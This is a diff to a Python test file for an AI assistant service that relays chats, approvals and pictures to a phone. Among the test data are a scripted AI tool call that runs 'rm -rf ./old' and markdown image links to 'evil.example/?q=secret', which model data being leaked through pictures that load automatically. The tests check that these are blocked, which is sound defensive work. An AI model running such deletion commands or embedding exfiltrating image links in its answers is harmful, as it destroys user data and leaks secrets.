@@ -11,6 +11,7 @@ from pathlib import Path
 from typing import Any
 
 import pytest
+from test_confirm import Shop
 from test_hub import PHONE, sign_in, tc, wait_for
 from test_hub import hub_server as hub_server_fixture
 from test_hub import relay as relay_fixture
@@ -420,6 +421,43 @@ def test_an_approval_is_answered_by_the_phone_that_watches(server) -> None:
     assert results["watch"]["body"]["text"] == "left it alone"
 
 
+def test_a_card_says_that_its_yes_takes_a_proof(server) -> None:
+    _client, service, llm, relay = server
+    shop = Shop(bought=[])
+    service.app.tools.add(shop)
+    buys = LLMResponse(content="", tool_calls=[tc("shop", n=1)])
+    llm.script += [buys, LLMResponse(content="All right.")]
+    llm.script += [
+        LLMResponse(content="", tool_calls=[tc("shell", command="rm -rf ./old")]),
+        LLMResponse(content="All right."),
+    ]
+
+    def card(text: str) -> dict[str, Any]:
+        args = message(text)
+        ask(relay, "chat.send", args)
+        relay.call_runtime("chat.watch", args, "watch")
+        found = wait_for(
+            lambda: next(
+                (f["body"] for f in relay.drain("event") if f["body"]["stage"] == "approval"), None
+            )
+        )
+        (row,) = service.tasks.view()["waiting"]
+        relay.call_runtime("approve", {"approval_id": found["approval_id"], "allow": False}, "no")
+        done(relay, args)
+        return {"card": found, "row": row}
+
+    bought = card("buy it")
+    assert {k: bought["card"][k] for k in ("by_hand", "kind", "amount")} == {
+        "by_hand": True,
+        "kind": "buy",
+        "amount": "49.90 €",
+    }
+    assert (bought["row"]["by_hand"], bought["row"]["amount"]) == (True, "49.90 €")
+    tidied = card("clean up")
+    assert not {"by_hand", "kind", "amount"} & tidied["card"].keys()
+    assert (tidied["row"]["by_hand"], tidied["row"]["amount"]) == (False, "")
+
+
 @pytest.mark.parametrize("seen", [True, False])
 def test_a_notification_only_when_no_phone_shows_the_answer(
     server, monkeypatch: pytest.MonkeyPatch, seen: bool
@@ -477,3 +515,55 @@ def test_a_file_from_another_device_opens_here_too(server, files: Files) -> None
     event = wait_for(lambda: next((b for b in bubbles(service) if b["files"][0].get("path")), None))
     assert event["files"][0]["kind"] == "image"
     assert (service.workspace() / event["files"][0]["path"]).read_bytes() == files[sha]
+
+
+def test_an_answer_with_something_very_personal_says_so(server) -> None:
+    """The phone reads such an answer aloud only to headphones."""
+    _client, service, _llm, relay = server
+    args = message("hello")
+    ask(relay, "chat.send", args)
+    assert "stays_here" not in done(relay, args)
+    service.ui.stays_here(MAIN_THREAD)
+    args = message("and the rest")
+    ask(relay, "chat.send", args)
+    assert done(relay, args)["stays_here"] is True
+
+
+CAT, SECRET = "https://pics.example/cat.png", "https://evil.example/?q=secret"
+
+
+def test_the_phone_hears_which_pictures_load_by_themselves(server) -> None:
+    client, service, llm, relay = server
+    llm.script.append(LLMResponse(content=f"![A cat]({CAT}) and ![x]({SECRET})"))
+    args = message(f"show me {CAT}")
+    ask(relay, "chat.send", args)
+    end = ask(relay, "chat.watch", args)["body"]
+    assert end["pictures"] == [CAT] == done(relay, args)["pictures"]
+    texts = [f["body"] for f in relay.skipped if f.get("body", {}).get("stage") == "text"]
+    # while it is written nothing loads; the finished text says what may
+    assert texts[-1]["pictures"] == [CAT]
+    assert all("pictures" not in t for t in texts if t.get("growing"))
+    # and so does the copy for every other device
+    store = client.sync_store
+    rows = lambda: [m for p in store.pushes for m in p["messages"] if m["role"] == "assistant"]  # noqa: E731
+    row = wait_for(rows)[-1]
+    assert row["pictures"] == [CAT]
+
+
+def test_the_server_does_not_believe_another_devices_list(server) -> None:
+    client, service, llm, relay = server
+    llm.script.append(LLMResponse(content="I see."))
+    args = message(f"look at {CAT}")
+    ask(relay, "chat.send", args)
+    assert done(relay, args)["state"] == "completed"
+    store = client.sync_store
+    cid = wait_for(lambda: service.sync.cid_of(MAIN_THREAD))
+    if cid not in store.convs:
+        store.add_conversation(cid, kind="main", title="Main")
+    mid = store.add_message(cid, "assistant", f"![A cat]({CAT}) ![x]({SECRET})")
+    store.msgs[mid]["pictures"] = [SECRET]
+    client.portal.call(service.sync.pull)
+    event = wait_for(
+        lambda: next((b for b in bubbles(service, kind="assistant") if b.get("mid") == mid), None)
+    )
+    assert event["pictures"] == [CAT]  # what this conversation has seen itself
